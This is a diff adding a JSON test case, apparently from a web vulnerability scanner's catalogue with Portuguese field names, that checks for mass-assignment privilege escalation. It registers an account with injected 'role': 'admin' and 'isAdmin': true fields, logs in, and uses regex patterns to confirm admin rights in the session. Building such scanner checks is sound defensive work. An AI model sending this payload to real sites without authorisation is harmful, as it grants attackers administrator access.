@@ -1,0 +1,69 @@
+{
+  "id": "mass_assignment_privilegio",
+  "descricao": "Testa atribuicao em massa (Mass Assignment) de campos administrativos no auto-cadastro.",
+  "categoria_evidencia": "IMPACTO_CONFIRMADO",
+  "vetor": "mass_assignment_privilegio",
+  "origem": "catalogo_base",
+  "ativo": true,
+  "manter_cookies": true,
+  "etapas": [
+    {
+      "nome": "cadastro_com_privilegio",
+      "metodo": "POST",
+      "path_template": "{register_endpoint}",
+      "headers": {"Accept": "application/json"},
+      "body_json": {
+        "email": "{{rand_email}}",
+        "username": "{{rand_user}}",
+        "password": "{{rand_pass}}",
+        "passwordRepeat": "{{rand_pass}}",
+        "role": "admin",
+        "isAdmin": true
+      },
+      "criterios": {
+        "status_esperado": [200, 201],
+        "content_type_esperado": "application/json",
+        "regex_corpo": "(?i)(\"role\"\\s*:\\s*\"(admin|superadmin|superuser|root|staff)\"|\"is_?admin\"\\s*:\\s*true)",
+        "exigir_diferenca_soft404": true
+      },
+      "opcional": true,
+      "continuar_ao_falhar": true,
+      "gerar_prova": true
+    },
+    {
+      "nome": "login_privilegio",
+      "metodo": "POST",
+      "path_template": "{login_endpoint}",
+      "headers": {"Accept": "application/json"},
+      "body_json": {
+        "email": "{{rand_email}}",
+        "username": "{{rand_user}}",
+        "password": "{{rand_pass}}"
+      },
+      "criterios": {
+        "status_esperado": [200, 201],
+        "exigir_diferenca_soft404": false
+      },
+      "extrair_variaveis": [
+        {"nome": "session_token", "expressao": "json:authentication.token|token|access_token|jwt|data.token", "obrigatoria": false}
+      ],
+      "opcional": true,
+      "gerar_prova": false
+    },
+    {
+      "nome": "verificacao_role_sessao",
+      "metodo": "GET",
+      "path_template": "{auth_check_endpoint}",
+      "headers": {"Accept": "application/json"},
+      "criterios": {
+        "status_esperado": [200],
+        "content_type_esperado": "application/json",
+        "regex_corpo": "(?i)(\"role\"\\s*:\\s*\"(admin|superadmin|superuser|root|staff)\"|\"is_?admin\"\\s*:\\s*true)",
+        "exigir_diferenca_soft404": true
+      },
+      "opcional": true,
+      "continuar_ao_falhar": true,
+      "gerar_prova": true
+    }
+  ]
+}
